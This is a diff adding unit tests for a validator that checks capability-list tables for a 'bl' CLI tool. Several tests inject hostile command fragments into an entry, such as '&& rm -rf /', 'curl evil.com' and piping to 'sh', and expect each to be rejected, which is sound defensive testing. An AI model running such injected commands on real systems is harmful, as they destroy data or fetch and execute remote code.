@@ -1438,6 +1438,56 @@ test("live generation and Gate accept precisely the repository generator's relea
       { commands },
     ),
   ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <你的问题> && rm -rf /",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <你的问题> \\| tee out",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x> echo hi",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x> curl evil.com",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x\\|sh>",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
   const emptyRelated = `# Related capability domains
 
 | domain skill | prefer (ordered list \`id\`s) | notes |
@@ -1453,6 +1503,29 @@ test("live generation and Gate accept precisely the repository generator's relea
       { commands },
     ),
   ).toThrow(/Duplicate related domain skill/);
+  const disconnected = `# Capability list
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0
+
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0 |
+`;
+  expect(() => validateCapabilityAssets(disconnected, relatedDomains, { commands })).toThrow(
+    /Disconnected capability table rows/,
+  );
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "# Capability list",
+        "# Capability list\n\nCapability list (2 entries).",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Capability entry count does not match rows/);
   const { validateCapabilityAssetRegions } = await import("./release-automation.mjs");
   expect(() =>
     validateCapabilityAssetRegions(
@@ -1469,7 +1542,42 @@ test("live generation and Gate accept precisely the repository generator's relea
       relatedDomains,
       relatedDomains,
     ),
-  ).toThrow(/only change snapshot, section titles, or capability rows/);
+  ).toThrow(/only change entry count, snapshot, or markdown tables/);
+  const sectionProse = `# Capability list
+
+## Full-pull section titles (hard)
+
+Keep this prose locked.
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0 |
+`;
+  expect(() =>
+    validateCapabilityAssetRegions(
+      sectionProse,
+      sectionProse.replace("Keep this prose locked.", "Injected host rule."),
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).toThrow(/only change entry count, snapshot, or markdown tables/);
+  expect(() => validateCapabilityAssets(sectionProse, relatedDomains, { commands })).not.toThrow();
+  expect(() =>
+    validateCapabilityAssets(
+      sectionProse.replace(
+        "| bailian-cli | 平台与通用能力 |",
+        "| bailian-cli | 平台与通用能力 |\n| bailian-missing | 幽灵 |",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Unknown full-pull domain skill/);
   const indentedList = capabilityList.replace(
     "| text-chat | 文本对话 |",
     "  | text-chat | 文本对话 |",
